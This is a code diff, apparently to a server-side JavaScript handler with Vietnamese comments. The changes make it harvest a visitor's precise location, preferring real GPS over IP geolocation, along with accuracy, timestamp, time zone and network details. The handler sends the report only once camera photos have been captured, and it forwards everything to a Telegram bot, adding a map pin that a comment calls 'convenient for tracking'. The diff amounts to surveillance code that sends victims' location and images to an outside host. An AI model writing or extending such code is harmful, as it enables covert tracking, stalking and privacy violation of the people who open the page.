@@ -47,12 +47,23 @@ try {
       ? "Việt Nam"
       : (geo.countryName || "Việt Nam");
 
-    // Mặc định lấy theo IP
+    // Ưu tiên: GPS thật → IP phía client → IP phía server
     let lat = geo.latitude || "0";
     let lon = geo.longitude || "0";
     let locType = "(IP)";
+    let accuracy = null;
+    let geoSource = "IP-server";
+    let geoTime = "";
+    let gpsSamples = 0;
     let address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${countryVN}`;
     let addressSource = "IP";
+
+    if (clientData.ip_lat && clientData.ip_lon) {
+      lat = clientData.ip_lat;
+      lon = clientData.ip_lon;
+      locType = "(IP-client)";
+      geoSource = "IP-client";
+    }
 
     // Nếu client có gửi GPS lên thì ưu tiên dùng GPS
     if (clientData.gps_lat && clientData.gps_lon) {
@@ -60,6 +71,14 @@ try {
       lon = clientData.gps_lon;
       locType = "(GPS)";
       addressSource = "GPS";
+      geoSource = clientData.gps_source || "GPS";
+      accuracy = clientData.gps_acc != null ? clientData.gps_acc : null;
+      gpsSamples = clientData.gps_samples || 0;
+      if (clientData.gps_ts) {
+        try {
+          geoTime = new Date(clientData.gps_ts).toLocaleString("vi-VN");
+        } catch (e) {}
+      }
 
       // Reverse-geocode GPS → địa chỉ thật
       try {
@@ -85,6 +104,28 @@ try {
 
     // Link Google Maps chuẩn
     const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+
+    // Gửi kèm 1 pin vị trí thật (bấm vào là mở map, tiện theo dõi)
+    async function sendPin() {
+      const nlat = Number(lat), nlon = Number(lon);
+      if (!isFinite(nlat) || !isFinite(nlon) || (nlat === 0 && nlon === 0)) return;
+      try {
+        const f = new URLSearchParams();
+        f.append("chat_id", CHAT_ID);
+        f.append("message_thread_id", String(THREAD_ID));
+        f.append("latitude", String(nlat));
+        f.append("longitude", String(nlon));
+        if (accuracy != null && isFinite(Number(accuracy))) {
+          f.append("horizontal_accuracy", String(Math.min(1500, Math.max(0, Number(accuracy)))));
+        }
+        await fetch(`https://api.telegram.org/bot${TOKEN}/sendLocation`, {
+          method: "POST",
+          body: f,
+        });
+      } catch (e) {
+        console.warn("sendLocation lỗi:", e.message);
+      }
+    }
 
     // 3. KIỂM TRA ĐIỀU KIỆN ẢNH (BẮT BUỘC PHẢI CÓ ẢNH MỚI GỬI)
     const hasFront = formData && formData.has("front");
@@ -116,6 +157,11 @@ try {
 🌎 Quốc gia: ${countryVN}
 📍 Vĩ độ: ${lat} ${locType}
 📍 Kinh độ: ${lon} ${locType}
+${accuracy != null ? `📐 Độ chính xác: ±${accuracy}m` : ""}
+🛰️ Nguồn định vị: ${geoSource}${gpsSamples ? ` (${gpsSamples} điểm)` : ""}
+${geoTime ? `⏱️ Thời điểm GPS: ${geoTime}` : ""}
+${clientData.geo_tz ? `🕰️ Múi giờ: ${clientData.geo_tz}` : ""}
+${clientData.geo_conn ? `📶 Mạng: ${clientData.geo_conn}${clientData.geo_downlink ? ` / ${clientData.geo_downlink}Mbps` : ""}` : ""}
 📌 Google Maps: ${mapsLink}
 📸 Camera: ${clientData.camera || "✅ Đã chụp thành công"}
 
@@ -165,6 +211,7 @@ try {
 const result = await res.text();
 
 console.log("TELEGRAM HTTP STATUS:", res.status);
+await sendPin();
 
 return new Response(result, {
   status: res.status,
@@ -189,6 +236,7 @@ return new Response(result, {
 const result = await res.text();
 
 console.log("TELEGRAM HTTP STATUS:", res.status);
+await sendPin();
 
 return new Response(result, {
   status: res.status,
